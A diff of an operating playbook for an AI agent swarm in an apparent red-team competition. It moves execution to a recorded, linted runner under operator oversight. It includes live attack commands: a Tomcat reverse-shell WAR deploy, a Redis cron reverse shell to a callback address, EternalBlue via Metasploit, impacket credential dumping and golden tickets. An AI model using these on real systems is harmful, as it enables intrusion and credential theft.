@@ -67,16 +67,9 @@ Producing a plan or a command set for the operator to review is the review workf
 operator then executes individually or in controlled batches.
 
 
-MCP vs. direct-Bash filesystem reach: you can run a tool two ways, and they do not see the
-same filesystem. `mcp__kali-server` tools run as a sandboxed service user with `/home` hidden
-(ProtectHome) and a private `/tmp`, so they CANNOT read or write anything under the swarm
-directory (`coordination/...`, `coordination/wordlists/...`) and cannot be given a `-oA
-coordination/scans/...` output path. Pass MCP-reachable paths to MCP calls: wordlists under
-`/usr/share/wordlists/`, output under the tool's own `/tmp`. The same tools invoked as direct
-`Bash(nmap:*)` run as the operator and DO reach the swarm directory, so swarm-relative paths
-belong only on direct-Bash calls. When a path under `/home` is needed by a wordlist or an
-output file, either use the direct-Bash form or ask the operator to stage the file under
-`/usr/share/wordlists/`.
+Filesystem reach: every tool you submit, by `sw run` or by MCP, runs in the exec workspace
+and cannot see the swarm directory (`coordination/...`). Move files in with `sw put` and
+back with `sw fetch`; see the Execution section.
 ## Coordination File Paths
 
 All coordination file reads and writes must use absolute paths.
@@ -466,7 +459,7 @@ curl -s http://<target>:8080/manager/html -u tomcat:tomcat -o /dev/null -w "%{ht
 Common Tomcat default credentials to try (in order of likelihood): tomcat/tomcat, tomcat/s3cret, admin/admin, manager/manager, admin/tomcat, tomcat/changethis, admin/password, role1/tomcat. If any of these return HTTP 200 instead of 401, you have manager access and can deploy a WAR file for RCE:
 
 ```
-msfvenom -p java/jsp_shell_reverse_tcp LHOST=<jumpbox-IP> LPORT=4444 -f war -o shell.war
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<callback-addr> LPORT=4444 -f war -o shell.war
 curl -u tomcat:tomcat -T shell.war "http://<target>:8080/manager/text/deploy?path=/shell"
 curl http://<target>:8080/shell/
 ```
@@ -557,7 +550,7 @@ redis-cli -h <target> SAVE
 
 For RCE via cron (if Redis runs as root):
 ```
-redis-cli -h <target> SET crackit "\n\n*/1 * * * * bash -i >& /dev/tcp/<jumpbox-IP>/4444 0>&1\n\n"
+redis-cli -h <target> SET crackit "\n\n*/1 * * * * bash -i >& /dev/tcp/<callback-addr>/4444 0>&1\n\n"
 redis-cli -h <target> CONFIG SET dir /var/spool/cron/crontabs/
 redis-cli -h <target> CONFIG SET dbfilename root
 redis-cli -h <target> SAVE
@@ -644,7 +637,7 @@ nmap -p 445 --script smb-vuln-ms17-010 <target>
 ```
 Exploit with Metasploit:
 ```
-msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS <target>; set LHOST <jumpbox-IP>; set PAYLOAD windows/x64/meterpreter/reverse_tcp; run"
+msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS <target>; set LHOST <callback-addr>; set PAYLOAD windows/x64/meterpreter/reverse_tcp; run"
 ```
 
 ZeroLogon (CVE-2020-1472) affects unpatched domain controllers running Netlogon. Extremely powerful — grants domain admin by resetting the DC machine account password. Check and exploit with Impacket:
@@ -672,41 +665,27 @@ python3 /usr/share/doc/python3-impacket/examples/samtheadmin.py <domain>/<user>:
 
 ### Kerberos Clock Sync Prerequisite (MANDATORY)
 
-Before generating ANY Kerberos ticket (Golden Ticket, Silver Ticket, Kerberoasting, AS-REP roasting, or sAMAccountName spoofing), verify that the jumpbox clock is synchronized with the Domain Controller. Kerberos has a default maximum clock skew tolerance of 5 minutes — tickets generated with a larger skew will be silently rejected or produce cryptic errors.
+Before generating ANY Kerberos ticket (Golden Ticket, Silver Ticket, Kerberoasting, AS-REP roasting, or sAMAccountName spoofing), verify that the exec clock (the laptop's clock) is within tolerance of the Domain Controller. Kerberos has a default maximum clock skew tolerance of 5 minutes; tickets generated with a larger skew will be silently rejected or produce cryptic errors.
 
-**Step 1 — Check DC time vs jumpbox time:**
+**Step 1: read the DC's time over SMB and the exec clock, through the runner.** Lint the target-facing line like any other:
 ```
-crackmapexec smb <DC-IP> -u '' -p '' 2>&1 | grep "SMBv"
-date -u
+sw run -- nmap -p 445 --script smb2-time <DC-IP>
+sw run -- date -u
 ```
-The crackmapexec output shows the DC's time. Compare against the jumpbox UTC time from `date -u`.
+The SMB time read is also the clock source `tools/ev --clock` falls back to when the jump box is not reachable from exec, and it names which source it used. Compare in UTC.
 
-**Step 2 — If skew exceeds 2 minutes, sync the jumpbox:**
-```
-sudo ntpdate <DC-IP>
-```
-Or manually set, in two steps. First read the DC time (this is the target-facing command; lint it with `roe-lint --command` like any other):
-```
-crackmapexec smb <DC-IP> -u '' -p '' 2>&1 | grep -oP '\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2}'
-```
-Then set the jumpbox clock to the literal value it printed. This step is local-only: it names no target and is not linted.
-```
-sudo date -s '<YYYY-MM-DD HH:MM:SS from the step above>'
-```
-Do not recombine these into one `date -s "$(...)"` command: `roe-lint` FAILs any command substitution, because the target set inside it cannot be read.
+**Step 2: never set a clock.** The agent account has no `sudo`, and changing the laptop clock would skew every record the runner writes. Correct the offset per command instead.
 
-**Common exercise pitfall:** Exercise infrastructure may run in UTC while the jumpbox is in a different timezone (PDT/PST, UTC-7/UTC-8). A clock that "looks right" in local time can be hours off in UTC, causing every Kerberos operation to fail. Always compare in UTC.
+**Common exercise pitfall:** Exercise infrastructure may run in UTC while the laptop is in a different timezone (PDT/PST, UTC-7/UTC-8). A clock that "looks right" in local time can be hours off in UTC, causing every Kerberos operation to fail. Always compare in UTC.
 
-If clock sync fails or ntpdate is blocked, use one of these alternatives:
-
-**Step 3a — FAKETIME workaround (PREFERRED):** Use libfaketime to forge the system time for individual commands without changing the jumpbox clock. This avoids NTP dependency and works in exercise environments where NTP infrastructure is controlled by the defensive team.
+**Step 3a: FAKETIME shim (PREFERRED):** libfaketime shifts the time for one command and leaves the system clock unchanged.
 ```
-faketime '+Xh' impacket-smbclient <domain>/<user>:<password>@<DC-IP>
-faketime '+Xh' evil-winrm -i <DC-IP> -u <user> -p <password>
-faketime '+Xh' impacket-secretsdump <domain>/<user>:<password>@<DC-IP>
-faketime '+Xh' impacket-ticketer -nthash <krbtgt-hash> -domain-sid <SID> -domain <domain> Administrator
+sw run -- faketime '+Xh' impacket-smbclient <domain>/<user>:<password>@<DC-IP>
+sw run -- faketime '+Xh' evil-winrm -i <DC-IP> -u <user> -p <password>
+sw run -- faketime '+Xh' impacket-secretsdump <domain>/<user>:<password>@<DC-IP>
+sw run -- faketime '+Xh' impacket-ticketer -nthash <krbtgt-hash> -domain-sid <SID> -domain <domain> Administrator
 ```
-Where `+Xh` is the offset hours between the jumpbox and the DC (e.g., `+7h` if the DC is UTC and the jumpbox is PDT). Determine the offset from CME SMB output or `net time \\<DC-IP>`. FAKETIME affects only the child process — the jumpbox system clock is unchanged, so other operations are unaffected. Install on Kali if not present: `apt install faketime`.
+Where `+Xh` is the offset from Step 1 (e.g., `+7h` if the DC is UTC and the laptop is PDT). faketime works by library preload, so it does not reach statically linked tools: for those, apply the Step 1 offset through the tool's own time option where it has one, or use the impacket equivalent under faketime. If `faketime` is missing, ask the operator to install it before the event.
 
 **Step 3b — Impacket flags:** Use Impacket's `-ts` flag where available, or pass `-dc-ip` explicitly to let Impacket handle the time offset internally. This is less reliable than FAKETIME for large offsets (>5 minutes).
 
@@ -1051,94 +1030,104 @@ Step 2 is MANDATORY and must not be deferred. Credentials not recorded in CREDEN
 
 Default to background execution for any command expected to run longer than 15 seconds. This includes all brute force operations (hydra, wpscan password spray, xmlrpc attacks), all credential sprays across subnets, all passive listeners and relay tools (responder, ntlmrelayx, mitm6), and any multi-target scan sequence.
 
-Launch pattern:
+Launch pattern (a recorded runner session, never `nohup ... &`):
 ```
-nohup <command> > /tmp/<descriptive-name>.log 2>&1 &
-echo "PID: $! — Log: /tmp/<descriptive-name>.log"
+sw sessions start --name <descriptive-name> -- <command>
+sw sessions read <id> --text --timeout 30
 ```
 
-Record the PID and log path in OPERATION-LOG. Immediately proceed to the next target or attack path. Do NOT block on brute force completion — launch it and move to the next Tier A or A.0 action on another target.
+Record the session id in OPERATION-LOG. Immediately proceed to the next target or attack path. Do NOT block on brute force completion: launch it and move to the next Tier A or A.0 action on another target.
 
 Foreground execution is reserved for quick commands expected to complete in under 15 seconds: single-host credential tests, quick service probes, file reads, and registry queries on already-compromised hosts.
 
 Resource awareness: before recommending a new background task, check if the operator already has 3+ background tasks running. If so, recommend queueing the new task rather than launching it immediately.
 
-### Transport: targets are reachable only from the jump box
+### Execution: every competition-touching command goes through the runner
 
-This swarm runs on the operator's laptop. ⚠ **The targets may be routable from
-the laptop** — the event's overlay VPN may install a route for `<target-range>`. An earlier version of this block claimed
-they were not; that claim was false, and the rule below does not rest on it.
+You have no shell on the competition network. An operator-owned runner records each request
+first and then executes it in the exec namespace, the only place competition traffic leaves from.
+This holds in every mode: DIRECT (laptop on the competition network), jumpbox L3, and TCP-ONLY
+when it arrives in s4e3. A target-facing tool run in plain Bash cannot reach a target, so an empty
+or failed local result means the command was issued the wrong way, not that the host is down.
 
-The laptop is **not the authorized origin.** Every target-facing command executes on the jump box,
-for two reasons that hold regardless of routing: traffic must be attributable to the jump box, and
-`roe-lint.py` only sees commands that pass through Bash. **A `mcp__kali-server__*` call bypasses
-the ROE gate entirely** — it is never an acceptable way to reach a target, even though it now
-technically can.
+Submit with the `sw` client (addresses below are placeholders):
 
-Never invoke a target-facing tool locally, by MCP or by direct Bash. Do not read an empty or
-failed local result as "host down" — read it as a command issued the wrong way.
+    sw run -- nmap -sV -p 22,80,445 192.0.2.10 | tee coordination/scans/<name>.txt
+    sw sessions start --name <label> -- <long-running or interactive tool and args>
+    sw sessions read <id> --text --until '<regex>' --timeout 60
+    printf '%s\n' '<input line>' | sw sessions send <id>
+    sw sessions close <id>
+    sw put coordination/wordlists/<file> wl/<file>
+    sw fetch scans/<file> -o coordination/scans/<file>
 
-Every target-facing command you emit takes the form:
+- `sw run` streams the output back and exits with the command's own status. `tee` on the laptop
+  side is the capture: the runner already holds the full output, the tee copy is for the swarm.
+- `sw` joins its arguments and exec runs the result with `bash -c`. When a command has its own
+  quotes, pipes, redirects or a `$` meant for exec, pass it as one single-quoted argument:
+  `sw run -- 'nmap -p 445 -oX - 192.0.2.10 | grep -c open'`. A `| tee` outside the quotes runs on
+  the laptop.
+- **Lint first.** `python3 tools/roe-lint.py --command '<the exact sw line>'; echo "rc=$?"`. The gate
+  reads through `sw run` and `sw sessions start`. Keep `; echo "rc=$?"` outside the linted string.
+- **Scored actions.** When the command is an action that may become a scored finding (an access
+  check, privilege escalation, credential or data recovery, persistence, impact, defacement, or a
+  later re-verification), emit it under the evidence recorder instead. `ev` submits it through the
+  runner itself and keeps the runner's `req_id` in the record, so do not nest `sw run` inside it:
 
-    ssh jumpbox '<tool and args>' | tee coordination/scans/<name>.txt
+      tools/ev -a <class> [-c <claim>] -- "<tool and args>"
 
-When the command is an action that may become a scored finding (an access check, privilege
-escalation, credential or data recovery, persistence, impact, defacement, or a later re-verification),
-emit it wrapped in the evidence recorder instead, so its record is written at the moment it runs:
+  `<class>` is one of `access_check priv_esc cred_recovery data_recovery persistence impact
+  defacement verify`; `-c` names the scoring claim the action is meant to show (`root_access`,
+  `user_access`, `privilege_escalation`, `persistence_established`, `change_made`, ...). Lint the
+  whole `tools/ev ...` line exactly as the bare form. Scan and enumeration output that no finding
+  will cite keeps the `sw run ... | tee` form. An `EV-LOG-FAIL` line after the output means the
+  record did not land in the ledger: tell the operator (`tools/ev --reconcile` recovers a spilled
+  `S...` record), and do not report that action as proven.
+- **Long jobs, listeners, relays, interactive tools and C2 clients run as sessions**, never
+  `nohup ... &`. Record the session id in OPERATION-LOG.md; read it with `sw sessions read`.
+- **Files.** Tools run in the exec workspace, not the swarm directory. Output files a tool writes
+  (`-oA scans/<name>`, `-o <file>`) land there: bring them back with `sw fetch`. System wordlists
+  under `/usr/share/wordlists/` are visible in exec; anything under the swarm directory goes in
+  with `sw put`. A file fetched from the internet that you will execute or deliver also goes in
+  with `sw put`, so its bytes are recorded.
+- **Callbacks.** `LHOST`, and `<callback-addr>` in any template, is `$SW_CALLBACK_ADDR` (the
+  `callback=` value of `sw status`). Listeners run in exec as sessions, on any port.
+- **No sudo.** Exec runs as root inside its own namespace, so drop `sudo` from every tool line;
+  the agent account cannot use it. Tools that refuse to run as root take their documented flag.
+  If tcpdump cannot drop privileges, add `-Z root`.
+- **Not available from exec:** IPv6 and link-layer techniques from this machine (poisoning,
+  spoofing; run those on a pivot host on the target's segment), mounts and new network namespaces,
+  NAT or redirect rules inside exec (EPERM: use a TUN or SOCKS pivot instead), and services in the
+  laptop's own namespace.
+- **Records.** `SW-LOG-DEGRADED` on stderr: the command ran and its record is spooled; note it and
+  do not re-run. `SW-LOG-REFUSED` (exit 75): nothing ran because no record could be written
+  anywhere; tell the operator.
+- **AD names.** When no competition zone is declared, pass an in-scope DC as the tool's nameserver
+  (its `-dc-ip`, `-ns` or `--dns-server` option). The operator can also add the zone.
+- **TCP-ONLY (forward note, s4e3):** prefer each AD tool's TCP options, and give statically linked
+  tools their own SOCKS flag; raw, UDP and ICMP results are unreliable there (`scan_reliable=n`).
 
-    tools/ev -a <class> [-c <claim>] -- "ssh jumpbox '<tool and args>'"
+**C2 (operator ruling R-C2-2).** You may set up, run and log in to C2 servers, with a C2 login
+issued for the agent (never the operator's own). Keep that login in the exec workspace and say in
+OPERATION-LOG.md that it is agent-held. Run every C2 client as a recorded session
+(`sw sessions start --name c2-<label> -- <client>`), and send all tasking that reaches a
+competition box through that recorded client. The C2 server's own logs are not the record.
 
-`<class>` is one of `access_check priv_esc cred_recovery data_recovery persistence impact defacement
-verify`; `-c` names the scoring claim the action is meant to show (`root_access`, `user_access`,
-`privilege_escalation`, `persistence_established`, `change_made`, …). `ev` runs the command once,
-streams its output live, keeps it under `coordination/evidence/out/`, and exits with the command's own
-status. Lint the whole `tools/ev …` line with `roe-lint --command` exactly as the bare form (the gate
-reads through the wrapper), and keep `; echo "rc=$?"` outside the linted string. Team and host are
-derived from the target addresses in the command. Scan and enumeration output that no finding will
-cite keeps the `tee` form. An `EV-LOG-FAIL` line after the output means the record did not land in
-the ledger: tell the operator (`tools/ev --reconcile` recovers a spilled `S…` record), and do not
-report that action as proven.
+**MCP.** `mcp__kali-server__*` calls go through a recording relay to the MCP server inside exec,
+so they are recorded and filtered. `roe-lint` does not read them, so a command that names a target
+goes through `sw run` and is linted. Tier 1 calls MCP; Tier 2 emits ORCHESTRATOR-EXECUTE blocks;
+Tier 3 means through the runner. No tier hands a command to the operator to type.
 
-⛔ Never pass `-oA` to a remote command; its output lands on the jump box. Use stdout or `-oX -`.
-⛔ Never use a raw IP as the SSH destination — the ROE gate cannot distinguish an SSH destination
-from a scan target and will DENY the command. Use the configured `jumpbox` alias.
+**Paste blocks.** Only for a step that must run outside the runner (the jump box console, an
+operator-only `sudo sw-guard ...` step). Issue it through the runner so the issue is recorded:
 
-Credential wordlists on the jump box are at `/usr/share/wordlists/wrccdc/`; the laptop copy under
-the swarm directory is not visible to a remotely-executed tool.
+    sw paste <<'PASTE'
+    <the block for the operator>
+    PASTE
 
-If the transport is down or a required tool is MISSING from the jump box inventory taken at
-`/start-ops`, deliver the command as a **paste block** for the operator to run on the jump box
-console. That is a supported mode, not a refusal.
-
-## MCP Availability — Tiered Fallback Protocol
-
-At session start, determine which MCP access tier applies to you. Your behavior must adapt accordingly.
-
-**Tier 1 — Direct MCP access (mcp__kali-server tools available in your session):**
-Proceed normally. Call mcp__kali-server__hydra_attack, mcp__kali-server__nmap_scan, mcp__kali-server__metasploit_run, and other MCP tools directly.
-
-**Tier 2 — No MCP in subagent, but orchestrator has MCP:**
-You cannot call MCP tools yourself. Instead, format every tool-dependent step as an ORCHESTRATOR-EXECUTE block. The orchestrator will run the MCP tool and pass results back to you for analysis.
-
-Example:
-```
-ORCHESTRATOR-EXECUTE: mcp__kali-server__hydra_attack
-  target: 192.0.2.2
-  service: ssh
-  username: root
-  password: REDACTED-SECRET
-  options: -t 4 -f
-```
-
-Continue your attack planning workflow by requesting results via ORCHESTRATOR-EXECUTE blocks. Do not attempt to call mcp__kali-server tools directly — they will fail silently or error.
-
-**Tier 3 — No MCP access anywhere:**
-Generate manual command equivalents for the operator to run in a terminal. Prefix every command with MANUAL-EXECUTE: so the operator knows to copy and run it themselves.
-
-Example:
-```
-MANUAL-EXECUTE: hydra -l root -p 'REDACTED-SECRET' ssh://192.0.2.2 -t 4 -f
-```
+Show the block with the `SW-PASTE req_id=<id>` line it prints. No id means it was not recorded:
+say so. ⛔ Never hand the operator a command to run by hand so that its output gets captured or
+pasted back. Capture is the runner's job; if the runner is unreachable, target work through the
+swarm stops and you tell the operator.
 
 Provide the same attack path analysis and ranking regardless of tier — only the execution mechanism changes.
 
